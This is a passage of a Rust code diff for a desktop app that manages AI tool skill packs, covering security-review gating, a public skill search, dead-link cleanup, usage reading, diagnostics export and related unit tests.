             return Err(rejection.error.clone());
         }
     }
-    let job_id = (mutation.changed > 0)
+    // Choosing a tool again for a pack that failed there changes no setting, and is how to retry.
+    let retry = mutation.unchanged > 0 && changes.iter().any(|change| change.enabled);
+    let job_id = (mutation.changed > 0 || retry)
         .then(|| delivery_queue::request(delivery_queue::Depth::Links, "target", false).job_id);
     let state = build_skill_delivery_state(&root, &connection, &evidence, None)?;
     Ok(TargetMutationResult {
@@ -23237,7 +23421,7 @@ struct SourceLibraryResult {
     job_id: Option<u64>,
 }
 
-/// I-5: enabling a flagged pack needs `security_review_confirmed`.
+/// I-5: enabling a flagged pack needs the user's yes to the findings it has now.
 fn check_security_review(
     connection: &Connection,
     source_id: &str,
@@ -23307,30 +23491,28 @@ fn scan_unscanned_source(connection: &Connection, source_id: &str) -> Result<(),
         )
         .unwrap_or(0)
         > 0;
-    if scanned {
-        return Ok(());
+    if !scanned {
+        scan_installed(connection, source_id)?;
     }
-    let local_path: String = connection
-        .query_row(
-            "SELECT COALESCE(local_path, '') FROM sources WHERE id = ?1",
-            params![source_id],
-            |row| row.get(0),
-        )
-        .unwrap_or_default();
-    let folder = PathBuf::from(&local_path);
-    if local_path.is_empty() || !folder.is_dir() {
-        return Ok(());
-    }
+    Ok(())
+}
+
+/// Scans the files of a pack as they are now and records the result. `false`: its folder is
+/// gone, so there was nothing to scan and the record stays as it was.
+fn scan_installed(connection: &Connection, source_id: &str) -> Result<bool, SkillHubError> {
+    let Some(folder) = source_local_path(connection, source_id).filter(|path| path.is_dir()) else {
+        return Ok(false);
+    };
     let report = security_scan::scan_source_tree(&folder).map_err(SkillHubError::from)?;
     record_scan_report(connection, source_id, &report)?;
-    Ok(())
+    Ok(true)
 }
 
 #[tauri::command]
 async fn set_source_library_enabled(
     source_id: String,
     enabled: bool,
-    security_review_confirmed: bool,
+    review_token: Option<String>,
 ) -> Result<SourceLibraryResult, SkillHubError> {
     run_skillhub_task(move || {
         let (root, connection) = open_delivery_database()?;
@@ -23339,15 +23521,21 @@ async fn set_source_library_enabled(
         {
             return Err(SkillHubError::code("UNIT_NOT_FOUND").with_source(&source_id));
         }
+        let mut confirmed = false;
         if enabled {
             scan_unscanned_source(&connection, &source_id)?;
-            check_security_review(&connection, &source_id, security_review_confirmed)?;
+            confirmed = source_governance::review_still_current(
+                &connection,
+                &source_id,
+                review_token.as_deref().unwrap_or_default(),
+            )?;
+            check_security_review(&connection, &source_id, confirmed)?;
         }
         skill_delivery::set_source_library_enabled_rows(
             &connection,
             &source_id,
             enabled,
-            security_review_confirmed,
+            confirmed,
         )?;
         let _ = write_audit_event(
             &connection,
@@ -23360,7 +23548,7 @@ async fn set_source_library_enabled(
             serde_json::json!({
                 "sourceId": source_id,
                 "enabled": enabled,
-                "securityReviewConfirmed": security_review_confirmed,
+                "securityReviewConfirmed": confirmed,
             }),
         );
         if enabled {
@@ -23596,14 +23784,15 @@ async fn confirm_security_reviews(
             return Err(SkillHubError::code("INPUT_TOO_LONG")
                 .with_detail(format!("最多 {} 项", skill_delivery::MAX_BATCH_CHANGES)));
         }
-        let _guard = acquire_user_write_guard("确认安全检查")?;
         let (root, connection) = open_delivery_database()?;
         let tokens = review_tokens.unwrap_or_default();
-        let mut ordinary = Vec::new();
+        let held = sources_waiting_for_review(&connection)?;
         let mut released = Vec::new();
         let mut depth = delivery_queue::Depth::Links;
         let result = (|| -> Result<(), SkillHubError> {
             for id in &source_ids {
+                // One pack at a time: reading its files takes a while, and other saves go in between.
+                let _guard = acquire_user_write_guard("确认安全检查")?;
                 let pending = source_governance::pending_update(&connection, id)?;
                 match (pending, tokens.get(id)) {
                     (Some(p), Some(token)) if token == &p.token => {
@@ -23611,13 +23800,22 @@ async fn confirm_security_reviews(
                         released.push(id.clone());
                         depth = delivery_queue::Depth::Full;
                     }
-                    (None, None) => ordinary.push(id.clone()),
                     (None, Some(token))
-                        if source_governance::read_security_reviews(&connection, Some(id))?
-                            .iter()
-                            .any(|shown| &shown.review_token == token) =>
+                        if source_governance::review_still_current(&connection, id, token)? =>
                     {
-                        ordinary.push(id.clone())
+                        for id in source_governance::confirm_security_reviews(
+                            &connection,
+                            std::slice::from_ref(id),
+                        )? {
+                            // The button says 启用, and an import leaves a flagged pack switched off.
+                            skill_delivery::set_source_library_enabled_rows(
+                                &connection,
+                                &id,
+                                true,
+                                false,
+                            )?;
+                            released.push(id);
+                        }
                     }
                     _ => {
                         return Err("待确认的版本已变化，请重新打开安全检查。"
@@ -23626,23 +23824,29 @@ async fn confirm_security_reviews(
                     }
                 }
             }
-            released.extend(source_governance::confirm_security_reviews(
-                &connection,
-                &ordinary,
-            )?);
             let _ = write_audit_event(
                 &connection,
                 "source_security_reviewed",
                 "已查看技能包的安全检查结果",
                 serde_json::json!({ "sources": source_ids, "released": released }),
             );
-            skill_delivery::materialize_defaults(&connection)?;
             Ok(())
         })();
-        // A later pack can fail after an earlier one has already landed.
-        let job_id = (!released.is_empty()).then(|| {
-            delivery_queue::request_touching(depth, "security-review", false, &released).job_id
-        });
+        // A later pack can fail after an earlier one has already landed, and the check itself
+        // takes a pack out of use when its files hold something new.
+        released.extend(
+            sources_waiting_for_review(&connection)?
+                .difference(&held)
+                .cloned(),
+        );
+        let job_id = if released.is_empty() {
+            None
+        } else {
+            skill_delivery::materialize_defaults(&connection)?;
+            Some(
+                delivery_queue::request_touching(depth, "security-review", false, &released).job_id,
+            )
+        };
         result?;
         Ok(SecurityConfirmResult {
             reviews: source_governance::read_security_reviews(&connection, None)?,
@@ -23717,17 +23921,10 @@ struct OnboardingAgent {
 #[derive(Serialize)]
 #[serde(rename_all = "camelCase")]
 struct OnboardingExistingSkills {
-    importable: usize,
     already_managed: usize,
     duplicates: usize,
-    by_agent: Vec<OnboardingAgentCount>,
-}
-
-#[derive(Serialize)]
-#[serde(rename_all = "camelCase")]
-struct OnboardingAgentCount {
-    agent_id: String,
-    count: usize,
+    /// For each skill that can be brought in, the tools that have it.
+    found_in: Vec<Vec<String>>,
 }
 
 #[derive(Serialize)]
@@ -23769,26 +23966,15 @@ async fn get_onboarding_state() -> Result<OnboardingState, SkillHubError> {
         let state = build_skill_delivery_state(&root, &connection, &evidence, None)?;
         let existing_skills = skill_source::adopt_preview(&root, &connection, None)
             .ok()
-            .map(|preview| {
-                let mut by_agent = BTreeMap::<String, usize>::new();
-                for candidate in preview
+            .map(|preview| OnboardingExistingSkills {
+                already_managed: preview.already_managed,
+                duplicates: preview.duplicates,
+                found_in: preview
                     .candidates
-                    .iter()
+                    .into_iter()
                     .filter(|candidate| candidate.state == "new")
-                {
-                    for agent in &candidate.agent_ids {
-                        *by_agent.entry(agent.clone()).or_default() += 1;
-                    }
-                }
-                OnboardingExistingSkills {
-                    importable: preview.importable,
-                    already_managed: preview.already_managed,
-                    duplicates: preview.duplicates,
-                    by_agent: by_agent
-                        .into_iter()
-                        .map(|(agent_id, count)| OnboardingAgentCount { agent_id, count })
-                        .collect(),
-                }
+                    .map(|candidate| candidate.agent_ids)
+                    .collect(),
             });
         Ok(OnboardingState {
             status: state.onboarding.clone(),
@@ -23856,10 +24042,21 @@ async fn complete_onboarding(
         let mut ticket = delivery_queue::request(delivery_queue::Depth::Full, "onboarding", false);
         let adopt = if adopt_existing_skills {
             let preview = skill_source::adopt_preview_blocking(None)?;
+            let chosen = agent_ids
+                .iter()
+                .flat_map(|id| skill_delivery::agent_group(id, evidence.real_shared))
+                .collect::<HashSet<_>>();
             let ids = preview
                 .candidates
                 .iter()
                 .filter(|candidate| candidate.selected_by_default)
+                // What sits only in a tool that was not ticked stays there.
+                .filter(|candidate| {
+                    candidate
+                        .agent_ids
+                        .iter()
+                        .any(|agent| chosen.contains(agent.as_str()))
+                })
                 .map(|candidate| candidate.id.clone())
                 .collect::<Vec<_>>();
             if ids.is_empty() {
@@ -23897,6 +24094,31 @@ fn parse_skill_source_input(input: String) -> skill_source::ParsedSkillSource {
     skill_source::parse_skill_source_input(&input)
 }
 
+/// Looks the user's words up in the public directory skills.sh. Runs only when they ask for it.
+#[tauri::command]
+async fn search_public_skills(
+    query: String,
+) -> Result<Vec<skill_source::PublicSkill>, SkillHubError> {
+    run_skillhub_task(move || {
+        let words = query.trim().chars().take(100).collect::<String>();
+        let answer = github_http_agent()
+            .get("https://skills.sh/api/search")
+            .set("User-Agent", "AI-SkillHub")
+            .query("q", &words)
+            .query("limit", "30")
+            .timeout(Duration::from_secs(20))
+            .call()
+            .map_err(|error| error.to_string())
+            .and_then(|response| response.into_string().map_err(|error| error.to_string()))
+            .and_then(|body| {
+                serde_json::from_str::<Value>(&body).map_err(|error| error.to_string())
+            })
+            .map_err(|error| SkillHubError::code("NETWORK_FAILED").with_detail(error))?;
+        Ok(skill_source::public_skills_in(&answer))
+    })
+    .await
+}
+
 #[tauri::command]
 async fn pick_skill_source_path(
     app: tauri::AppHandle,
@@ -23930,6 +24152,35 @@ async fn list_agent_skills(
     .await
 }
 
+/// 删除失效链接: takes the dead links the user was shown out of one tool's skills folder.
+#[tauri::command]
+async fn remove_dead_agent_links(
+    agent_id: String,
+    paths: Vec<String>,
+) -> Result<skill_source::AgentSkillInventory, SkillHubError> {
+    run_skillhub_task(move || {
+        let _guard = acquire_user_write_guard("删除失效链接")?;
+        let (root, connection) = open_delivery_database()?;
+        let evidence = delivery_evidence(&connection, false)?;
+        let folder = evidence
+            .path(&agent_id)
+            .ok_or_else(|| SkillHubError::code("PATH_NOT_FOUND").with_agent(&agent_id))?;
+        // A skills folder that is itself a link belongs to someone else, as in every other write.
+        if external_skills::is_link(folder) {
+            return Err(SkillHubError::code("AGENT_DIR_EXTERNAL_LINK").with_agent(&agent_id));
+        }
+        let removed = skill_source::remove_dead_links(folder, &paths)?;
+        let _ = write_audit_event(
+            &connection,
+            "agent_dead_links_removed",
+            "已删除指向不存在位置的技能链接",
+            serde_json::json!({ "agentId": agent_id, "removed": removed }),
+        );
+        skill_source::list_agent_skills(&root, &connection, &evidence, &agent_id)
+    })
+    .await
+}
+
 #[tauri::command]
 async fn open_agent_skills_folder(agent_id: String) -> Result<(), SkillHubError> {
     run_skillhub_task(move || {
@@ -23944,6 +24195,52 @@ async fn open_agent_skills_folder(agent_id: String) -> Result<(), SkillHubError>
             .filter(|path| path.is_dir())
             .ok_or_else(|| SkillHubError::code("PATH_NOT_FOUND").with_agent(&agent_id))?;
         open_path_with_system(&path).map_err(SkillHubError::from)
+    })
+    .await
+}
+
+/// How often Claude Code ran each skill and when it last did (milliseconds).
+#[derive(Debug, Clone, PartialEq, Serialize)]
+#[serde(rename_all = "camelCase")]
+struct SkillUse {
+    count: u64,
+    last_used_at: u64,
+}
+
+/// Claude Code's own counter, the only one an AI tool keeps. It is not documented, so anything
+/// unexpected reads as "unknown" (None) and never as "never used".
+fn skill_usage_in(claude_config: &str) -> Option<HashMap<String, SkillUse>> {
+    let config: Value = serde_json::from_str(claude_config).ok()?;
+    let usage = config.get("skillUsage")?.as_object()?;
+    usage
+        .iter()
+        .map(|(name, entry)| {
+            let number = |key: &str| entry.get(key).and_then(Value::as_f64).map(|v| v as u64);
+            Some((
+                name.clone(),
+                SkillUse {
+                    count: number("usageCount")?,
+                    last_used_at: number("lastUsedAt")?,
+                },
+            ))
+        })
+        .collect()
+}
+
+#[tauri::command]
+async fn read_skill_usage() -> Result<Option<HashMap<String, SkillUse>>, SkillHubError> {
+    run_skillhub_task(|| {
+        let home = delivery_home_dir();
+        // `CLAUDE_CONFIG_DIR` moves this file into that folder; otherwise it sits beside `.claude`.
+        let folder = claude_config_root(&home);
+        let folder = if folder == home.join(".claude") {
+            home
+        } else {
+            folder
+        };
+        Ok(fs::read_to_string(folder.join(".claude.json"))
+            .ok()
+            .and_then(|config| skill_usage_in(&config)))
     })
     .await
 }
@@ -23967,15 +24264,37 @@ struct TroubleshootingReport {
     generated_at: String,
 }
 
+/// The report when the library itself can't be read, which is when it is needed most.
+fn write_report_without_library(folder: &Path, error: &SkillHubError) -> Result<(), SkillHubError> {
+    let text = format!(
+        "# AI SkillHub\n\n- {} · {} {}\n- 技能库打不开：{}（{}）\n- {}\n",
+        env!("CARGO_PKG_VERSION"),
+        std::env::consts::OS,
+        std::env::consts::ARCH,
+        error.message,
+        error.code,
+        // The report is there to be sent to someone.
+        adapter_doctor::redact_windows_user_segments(&error.detail)
+    );
+    fs::create_dir_all(folder)
+        .and_then(|()| fs::write(folder.join("latest-diagnostics-export.md"), text))
+        .map_err(|error| SkillHubError::code("SCRIPT_FAILED").with_detail(error.to_string()))
+}
+
 #[tauri::command]
 async fn export_troubleshooting_report() -> Result<TroubleshootingReport, SkillHubError> {
     run_skillhub_task(|| {
-        let (root, connection) = open_delivery_database()?;
-        run_release_gate_runner_in_connection(&root, &connection, "diagnostics-export")
-            .map_err(|error| SkillHubError::code("SCRIPT_FAILED").with_detail(error))?;
+        let root = resolve_legacy_root()?;
         let folder = private_state_dir(&root)
             .join("reports")
             .join(runner_report_folder("diagnostics-export"));
+        match open_delivery_database() {
+            Ok((root, connection)) => {
+                run_release_gate_runner_in_connection(&root, &connection, "diagnostics-export")
+                    .map_err(|error| SkillHubError::code("SCRIPT_FAILED").with_detail(error))?;
+            }
+            Err(error) => write_report_without_library(&folder, &error)?,
+        }
         Ok(TroubleshootingReport {
             report_path: folder
                 .join("latest-diagnostics-export.md")
@@ -24650,11 +24969,19 @@ fn validate_install_metadata(request: &InstallSkillSourceRequest) -> Result<(), 
     Ok(())
 }
 
-/// "already-managed" only means "the same pack" for a GitHub import, whose
-/// identity was checked against the folder's origin. A local folder or ZIP
-/// whose name matches another pack's folder, or a `/tree/` subfolder that the
-/// installed pack does not contain, would otherwise report success while
-/// nothing was added and the old pack was retargeted.
+fn holds_same_repository(installed: &Path, incoming: &Path) -> bool {
+    let repository = |path: &Path| {
+        github_origin_at(path)
+            .ok()
+            .flatten()
+            .and_then(|url| source_identity::canonical_github_identity(&url))
+    };
+    repository(incoming).is_some_and(|wanted| repository(installed) == Some(wanted))
+}
+
+/// "already-managed" only means that the folder exists. Another pack under the same name, or
+/// a `/tree/` subfolder that the installed pack does not contain, would otherwise report
+/// success while nothing was added and the old pack was retargeted.
 fn reject_unrelated_existing_target(
     connection: &Connection,
     record: &skill_source::ProbeRecord,
@@ -24668,6 +24995,14 @@ fn reject_unrelated_existing_target(
     let detail = if record.import_kind != "github" {
         format!(
             "技能库里已有同名文件夹「{folder}」，这次的内容没有加入，原有技能包也没有改动。请在“更多选项”里换一个名称后再添加。"
+        )
+    } else if record
+        .stage
+        .as_ref()
+        .is_some_and(|stage| !holds_same_repository(&target, &stage.path))
+    {
+        format!(
+            "技能库里已有同名文件夹「{folder}」，但它不是这个仓库，所以没有加入，原有技能包也没有改动。请先删除那个技能包，再添加这个仓库。"
         )
     } else if !record.scope_root.is_empty()
         && record
@@ -24798,6 +25133,7 @@ fn record_install_security_evidence(
             connection,
             source_id,
             &promotion.security_findings,
+            &promotion.security_unscanned,
         )?;
     }
     Ok(skill_delivery::pending_security_review(connection, source_id)?.is_some())
@@ -24944,17 +25280,12 @@ fn install_skill_source_blocking(
     }
     // A /tree/ subpath install keeps its scope on every later update.
     if !record.scope_root.is_empty() && !existing {
-        let skill_paths = probe
-            .skill_groups
+        // Every copy, where the preview lists a skill once: one of them is another tool's own.
+        let pack = Path::new(&promotion.target_path);
+        let skill_paths = collect_skill_dirs_from_source(&pack.join(&record.scope_root))
             .iter()
-            .flat_map(|group| group.parent.iter().chain(group.children.iter()))
-            .map(|node| {
-                if node.path.is_empty() {
-                    record.scope_root.clone()
-                } else {
-                    format!("{}/{}", record.scope_root, node.path)
-                }
-            })
+            .filter_map(|dir| dir.strip_prefix(pack).ok())
+            .map(|dir| dir.to_string_lossy().replace('\\', "/"))
             .collect::<Vec<_>>();
         record_explicit_skill_scope(&root, &promotion.target_path, &probe, &skill_paths)?;
     }
@@ -25003,9 +25334,6 @@ fn install_skill_source_blocking(
             }
         }
     }
-    if !existing {
-        apply_install_metadata(&connection, &source, &request)?;
-    }
     let existing_pending = record_install_security_evidence(
         &connection,
         &source.id,
@@ -25033,6 +25361,10 @@ fn install_skill_source_blocking(
         write_install_targets(&connection, &source.id, Some(&agent_ids), "install")?;
         "installed"
     };
+    // Last: whatever goes wrong with a name or a note, the tools chosen above stand.
+    if !existing {
+        apply_install_metadata(&connection, &source, &request)?;
+    }
     let _ = write_audit_event(
         &connection,
         "skill_source_installed",
@@ -25181,18 +25513,6 @@ fn set_install_metadata_overrides(
     let display_name = display_name.map(compact_note);
     let category = category.map(compact_note);
     let note = note.map(compact_note);
-    if display_name.as_ref().is_some_and(|name| name.len() > 120) {
-        return Err("来源名称过长，请控制在 120 个字符以内。".to_string());
-    }
-    if category
-        .as_ref()
-        .is_some_and(|category| category.len() > 80)
-    {
-        return Err("来源分类过长，请控制在 80 个字符以内。".to_string());
-    }
-    if note.as_ref().is_some_and(|note| note.len() > 2000) {
-        return Err("来源备注过长，请控制在 2000 个字符以内。".to_string());
-    }
     connection
         .execute(
             "INSERT INTO source_overrides (
@@ -25543,6 +25863,7 @@ pub fn run() {
             read_prompt_item,
             set_prompt_entry,
             open_prompt_source_folder,
+            open_github_repository,
             promote_staged_source_import,
             record_usage_event,
             refresh_source_popularity,
@@ -25562,6 +25883,7 @@ pub fn run() {
             get_onboarding_state,
             complete_onboarding,
             parse_skill_source_input,
+            search_public_skills,
             probe_skill_source,
             install_skill_source,
             discard_skill_source_probe,
@@ -25570,8 +25892,10 @@ pub fn run() {
             preview_adopt_external_skills,
             adopt_external_skills,
             list_agent_skills,
+            remove_dead_agent_links,
             open_agent_skills_folder,
             read_library_skill_document,
+            read_skill_usage,
             export_troubleshooting_report
         ])
         .run(tauri::generate_context!())
@@ -25990,18 +26314,21 @@ mod tests {
             std::env::temp_dir().join(format!("skillhub-claude-engine-{}", uuid::Uuid::new_v4()));
         let runtime = root.join("Claude").join("claude-code");
         fs::create_dir_all(&runtime).unwrap();
-        assert!(claude_desktop_code_executable(&root).is_none());
+        assert!(claude_desktop_code_executable(&root.join("Claude")).is_none());
         let misleading = runtime.join("plugins");
         fs::create_dir_all(&misleading).unwrap();
         fs::write(misleading.join("claude.exe"), b"fixture").unwrap();
-        assert!(claude_desktop_code_executable(&root).is_none());
+        assert!(claude_desktop_code_executable(&root.join("Claude")).is_none());
         let binary = runtime
             .join("2.1.286")
             .join("635c1867224a")
             .join("claude.exe");
         fs::create_dir_all(binary.parent().unwrap()).unwrap();
         fs::write(&binary, b"fixture; never execute").unwrap();
-        assert_eq!(claude_desktop_code_executable(&root), Some(binary));
+        assert_eq!(
+            claude_desktop_code_executable(&root.join("Claude")),
+            Some(binary)
+        );
         assert!(!root.join(".claude").exists());
         fs::remove_dir_all(root).unwrap();
     }
@@ -26058,6 +26385,14 @@ mod tests {
             Some(binary)
         );
         assert!(!roaming.exists());
+        // Where current versions keep it.
+        let current = local.join("Claude-Data/claude_pzs8sxrjxfjjc/claude-code/2.2.0/claude.exe");
+        fs::create_dir_all(current.parent().unwrap()).unwrap();
+        fs::write(&current, "fixture only").unwrap();
+        assert_eq!(
+            claude_desktop_code_installation(&roaming, &local),
+            Some(current)
+        );
         fs::remove_dir_all(root).unwrap();
     }
 
@@ -26439,7 +26774,7 @@ mod tests {
             "skill",
             "人工来源分类",
             "人工来源备注",
-            true,
+            Some(true),
         )
         .expect("source override should save");
         set_skill_metadata_override_in_connection(
@@ -26596,7 +26931,6 @@ mod tests {
             write_gates: Vec::new(),
             desktop_qa_checks: Vec::new(),
             usage_stats: Vec::new(),
-            audit_events: Vec::new(),
             diagnostics,
             index: IndexReport {
                 persisted: false,
@@ -27964,6 +28298,7 @@ mod tests {
 
     fn labelled_child(name: &str, description: &str) -> RouterChildLink {
         RouterChildLink {
+            library_name: name.to_string(),
             name: name.to_string(),
             absolute_path: format!("C:/sources/{name}/SKILL.md"),
             relative_path: format!("{name}/SKILL.md"),
@@ -28066,31 +28401,64 @@ mod tests {
     }
 
     #[test]
-    fn a_child_nothing_describes_keeps_its_authors_words() {
+    fn a_child_keeps_its_authors_words() {
         assert_eq!(
-            localized_router_child_summary(
+            router_child_summary(
                 "rdkit",
                 "Cheminformatics toolkit\n  for molecules. Use for figures."
             ),
             "Cheminformatics toolkit for molecules"
         );
-        assert_eq!(
-            localized_router_child_summary("empty", ""),
-            "用于处理“empty”相关任务"
-        );
+        assert_eq!(router_child_summary("empty", ""), "用于处理“empty”相关任务");
         let long = "word ".repeat(100);
-        let clipped = localized_router_child_summary("long", &long);
+        let clipped = router_child_summary("long", &long);
         assert_eq!(clipped.chars().count(), 161);
         assert!(clipped.ends_with('…'));
-        // What has an answer says it, and Chinese stays the author's own.
+        // Skills of one category stay different from each other.
         assert_eq!(
-            localized_router_child_summary("design-taste-frontend", "Preview pages."),
-            "用于界面设计、前端实现与体验优化"
+            router_child_summary("design-taste-frontend", "Preview pages."),
+            "Preview pages"
         );
+        assert_eq!(router_child_summary("x", "用于润色。"), "用于润色");
+    }
+
+    #[test]
+    fn the_report_is_written_when_the_library_cannot_be_opened() {
+        let folder = std::env::temp_dir().join(format!("skillhub-report-{}", uuid::Uuid::new_v4()));
+        let error = SkillHubError::code("INTERNAL").with_detail("database disk image is malformed");
+        write_report_without_library(&folder, &error).unwrap();
+        let text = fs::read_to_string(folder.join("latest-diagnostics-export.md")).unwrap();
+        assert!(text.contains("malformed") && text.contains(env!("CARGO_PKG_VERSION")));
+        fs::remove_dir_all(folder).unwrap();
+    }
+
+    #[test]
+    fn a_parents_line_tells_it_from_the_others_and_stays_short() {
+        let children = [
+            labelled_child("ponytail", "Lazy senior dev mode."),
+            labelled_child("ponytail-audit", "Audit."),
+        ];
+        // A known pack says what it is for, then what is in it.
+        let known = router_description("Ponytail--DietrichGebert", &children);
+        assert!(
+            known.starts_with("◈ 父 · 2 个子项 · 让 AI 写代码"),
+            "{known}"
+        );
+        assert!(known.ends_with("。含 ponytail、ponytail-audit"), "{known}");
+        // Any other pack is described by its only child, or by kinds of work and names.
         assert_eq!(
-            localized_router_child_summary("x", "用于润色。"),
-            "用于润色"
+            router_description(
+                "x--y",
+                &[labelled_child("rdkit", "Cheminformatics toolkit.")]
+            ),
+            "◈ 父 · 1 个子项 · Cheminformatics toolkit"
         );
+        let many = (0..40)
+            .map(|index| labelled_child(&format!("figure-{index}"), ""))
+            .collect::<Vec<_>>();
+        let line = router_description("x--y", &many);
+        assert!(line.starts_with("◈ 父 · 40 个子项 · 科研绘图。含 figure-0、figure-1"));
+        assert!(line.chars().count() <= 100);
     }
 
     #[test]
@@ -28688,20 +29056,146 @@ mod tests {
     }
 
     #[test]
-    fn switching_off_one_copy_keeps_the_same_named_copy_callable() {
+    fn one_switch_covers_every_copy_of_a_skill() {
         let (root, sources) = router_fixture("router-disabled-copy");
         let repo = sources.join("pack");
         write_router_skill(&repo.join("skills/x"), "x", "same", "same body");
         write_router_skill(&repo.join(".claude/skills/x"), "x", "same", "same body");
+        write_router_skill(&repo.join(".codex/skills/x"), "x", "same", "codex body");
+        write_router_skill(&repo.join("skills/y"), "y", "other", "y");
         let mut discovery = RouterDiscovery::all();
         discovery
             .disabled
             .insert(normalize_router_child_path(&router_child_absolute_path(
-                &repo.join("skills/x/SKILL.md"),
+                &repo.join(".claude/skills/x/SKILL.md"),
             )));
         let links = collect_child_skill_links_for_collection(&repo, &discovery);
-        assert_eq!(links.len(), 1, "{links:?}");
-        assert_eq!(links[0].relative_path, ".claude/skills/x/SKILL.md");
+        let names = links.iter().map(|link| &link.name).collect::<Vec<_>>();
+        assert_eq!(names, ["y"]);
+        let _ = fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn a_parent_lists_the_copies_its_tools_can_use_and_says_whose_they_are() {
+        let (root, sources) = router_fixture("router-host-copies");
+        let repo = sources.join("pack");
+        for (folder, body) in [
+            (".cursor/skills/x", "cursor"),
+            (".kiro/skills/x", "kiro"),
+            ("dist/hermes/skills/x", "hermes"),
+            ("plugin/skills/x", "every tool"),
+            ("skills-codex/x", "codex"),
+            // Made only for a tool SkillHub cannot reach: still better than nothing.
+            (".kiro/skills/only-here", "kiro"),
+        ] {
+            write_router_skill(
+                &repo.join(folder),
+                folder.rsplit('/').next().unwrap(),
+                "d",
+                body,
+            );
+        }
+        let links = collect_child_skill_links_for_collection(&repo, &RouterDiscovery::all());
+        let listed = links
+            .iter()
+            .map(|link| {
+                (
+                    router_child_host_variant(&link.relative_path),
+                    link.relative_path.as_str(),
+                )
+            })
+            .collect::<Vec<_>>();
+        assert_eq!(
+            listed,
+            [
+                ("其他工具", ".kiro/skills/only-here/SKILL.md"),
+                ("通用", "plugin/skills/x/SKILL.md"),
+                ("Codex", "skills-codex/x/SKILL.md"),
+                ("Cursor", ".cursor/skills/x/SKILL.md"),
+            ]
+        );
+        // The library and the install preview mean the copy the parent lists first.
+        assert_eq!(
+            skill_source::enumerate_skill_dirs(&repo),
+            [".kiro/skills/only-here", "plugin/skills/x"]
+        );
+        let _ = fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn a_skill_keeps_its_settings_when_a_better_copy_stands_for_it() {
+        let (root, sources) = router_fixture("index-better-copy");
+        let repo = sources.join("pack");
+        write_router_skill(&repo.join(".openclaw/skills/x"), "x", "d", "old");
+        write_router_skill(&repo.join("skills/x"), "x", "d", "main");
+        let source = test_source_card("source-pack", "pack", &repo, "");
+        // The index knew the skill by its other copy, under a name it gave to avoid another.
+        let pins = HashMap::from([(
+            child_path_key("github_sources\\pack\\.openclaw\\skills\\x"),
+            "pack__x".to_string(),
+        )]);
+        let scanned = scan_source_tree_skills(&sources, &[source], &HashMap::new(), &[], &pins);
+        assert_eq!(scanned.len(), 1);
+        assert_eq!(scanned[0].relative_path, "github_sources\\pack\\skills\\x");
+        assert_eq!(scanned[0].id, stable_id("skill", "pack__x"));
+        let _ = fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn a_switch_that_never_worked_goes_back_on_once() {
+        let (root, sources) = router_fixture("settle-switches");
+        let repo = sources.join("pack");
+        write_router_skill(&repo.join("skills/seen"), "seen", "d", "x");
+        write_router_skill(&repo.join("skills/hidden"), "hidden", "d", "x");
+        write_router_skill(&repo.join("skills/waiting"), "waiting", "d", "x");
+        let connection = open_index_database(&root).unwrap();
+        let skill = |name: &str| {
+            test_skill_card(
+                name,
+                "pack",
+                &format!("github_sources\\pack\\skills\\{name}"),
+                false,
+            )
+        };
+        persist_snapshot(
+            &root,
+            &test_snapshot(
+                &root,
+                vec![test_source_card("source-pack", "pack", &repo, "")],
+                vec![skill("seen"), skill("hidden"), skill("waiting")],
+                vec![],
+            ),
+        )
+        .unwrap();
+        for name in ["seen", "hidden", "waiting"] {
+            set_skill_enabled_override_in_connection(&connection, name, false).unwrap();
+        }
+        // What 3.3.3 left behind: a copy of one is still in the parent AI tools read. Another is
+        // there because syncing was paused when it was switched off.
+        write_generated_skill_safely(
+            &sources.join(ROUTER_HUB_FOLDER).join("pack/SKILL.md"),
+            &format!(
+                "{CHILD_SKILL_MARKER} `$seen` — d\n{CHILD_SKILL_MARKER} `$waiting` — d；来源文件：`C:/x/pack/skills/waiting/SKILL.md`"
+            ),
+        )
+        .unwrap();
+        settle_child_switches_once(&root, &connection).unwrap();
+        let on = |name: &str| {
+            read_indexed_skills(&connection)
+                .unwrap()
+                .iter()
+                .find(|skill| skill.name == name)
+                .unwrap()
+                .enabled
+        };
+        assert!(on("seen"));
+        assert!(!on("hidden"));
+        assert!(!on("waiting"));
+        // Only once: from now on the switch does what it says.
+        set_skill_enabled_override_in_connection(&connection, "seen", false).unwrap();
+        settle_child_switches_once(&root, &connection).unwrap();
+        assert!(!on("seen"));
+        drop(connection);
         let _ = fs::remove_dir_all(&root);
     }
 
@@ -29799,7 +30293,7 @@ mod tests {
             "mixed",
             "界面设计",
             "UI design reference",
-            false,
+            Some(false),
         )
         .expect("source override should save");
         set_source_rating_override_in_connection(&connection, "source-impeccable", 5)
@@ -29825,25 +30319,6 @@ mod tests {
     }
 
     #[test]
-    fn committed_source_delivery_failure_is_reported_after_save() {
-        let source = test_source_card(
-            "source-committed",
-            "committed-source",
-            Path::new("D:/committed-source"),
-            "https://github.com/example/committed-source.git",
-        );
-        let error = match source_mutation_result_after_commit(source, true, true, || {
-            Err("injected snapshot reload failure".to_string())
-        }) {
-            Ok(_) => panic!("delivery failure must not be reported as reconciled"),
-            Err(error) => error,
-        };
-
-        assert!(error.contains("来源信息已保存"));
-        assert!(error.contains("injected snapshot reload failure"));
-    }
-
-    #[test]
     fn structural_source_edit_returns_refreshed_snapshot() {
         let root = PathBuf::from("D:/structural-source");
         let source = test_source_card(
@@ -29854,10 +30329,7 @@ mod tests {
         );
         let expected = test_snapshot(&root, vec![source.clone()], Vec::new(), Vec::new());
 
-        let result = source_mutation_result_after_commit(source, false, true, || Ok(expected))
-            .expect("structural snapshot should load");
-
-        assert!(!result.delivery_reconciled);
+        let result = source_mutation_result_after_commit(source, true, || Ok(expected));
         assert_eq!(
             result
                 .snapshot
@@ -29877,12 +30349,9 @@ mod tests {
             "https://github.com/example/note-only-source.git",
         );
 
-        let result = source_mutation_result_after_commit(source, false, false, || {
+        let result = source_mutation_result_after_commit(source, false, || {
             panic!("note-only edit must not reload the full snapshot")
-        })
-        .expect("note-only save should remain compact");
-
-        assert!(!result.delivery_reconciled);
+        });
         assert!(result.snapshot.is_none());
     }
 
@@ -29907,18 +30376,24 @@ mod tests {
             )
             .expect("source row should be inserted");
 
-        let previous_enabled = save_source_metadata_and_tags_in_connection(
+        // Switched off in another window while this one still showed it as on.
+        connection
+            .execute(
+                "INSERT INTO source_overrides (source_id, enabled, updated_at)
